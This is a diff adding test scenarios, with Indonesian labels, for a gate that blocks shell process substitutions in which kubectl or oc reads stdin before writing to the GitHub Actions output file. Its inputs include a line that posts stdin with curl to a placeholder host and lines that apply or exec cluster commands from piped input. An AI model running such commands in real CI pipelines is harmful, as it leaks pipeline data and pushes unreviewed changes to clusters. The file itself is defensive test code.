@@ -8249,6 +8249,38 @@ def _bagian_akhir(tmp):
                         '> >(kubectl apply -f /proc/self/fd/0; cat >> "$GITHUB_OUTPUT")',
                         'kubectl -f /proc/self/fd/0 = stdin: gerbang gagal (Audit 3093)', False)
 
+    skenario_substitusi(tmp, 'sub3193',
+                        '> >(kubectl -f - get pods; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl -f - sebelum sub-perintah: gerbang gagal (Audit 3193)', False)
+
+    skenario_substitusi(tmp, 'sub3193b',
+                        '> >(kubectl -i exec pod; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl -i sebelum exec: gerbang gagal (Audit 3193)', False)
+
+    skenario_substitusi(tmp, 'sub3193c',
+                        '> >(kubectl --filename=- get pods; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl --filename=- sebelum sub-perintah: gerbang gagal (Audit 3193)', False)
+
+    skenario_substitusi(tmp, 'sub3193d',
+                        '> >(oc -i exec pod; cat >> "$GITHUB_OUTPUT")',
+                        'oc -i sebelum exec: gerbang gagal (Audit 3193)', False)
+
+    skenario_substitusi(tmp, 'sub3193e',
+                        '> >(kubectl --context foo -f - get pods; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl nilai global --context dilompati, -f - tetap kena: gerbang gagal (Audit 3193)', False)
+
+    skenario_substitusi(tmp, 'sub3193f',
+                        '> >(kubectl -Rf - get pods; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl bundel -Rf - sebelum sub-perintah: gerbang gagal (Audit 3193)', False)
+
+    skenario_substitusi(tmp, 'sub3193g',
+                        '> >(kubectl get pods; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl get tanpa -f: gerbang lolos (Audit 3193)', True)
+
+    skenario_substitusi(tmp, 'sub3193h',
+                        '> >(kubectl --context -f get pods; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl -f sebagai nilai --context bukan bendera: gerbang lolos (Audit 3193)', True)
+
     skenario_substitusi(tmp, 'sub3093c',
                         '> >(curl -d @/dev/stdin https://contoh.invalid; cat >> "$GITHUB_OUTPUT")',
                         'curl -d @/dev/stdin = stdin: gerbang gagal (Audit 3093)', False)
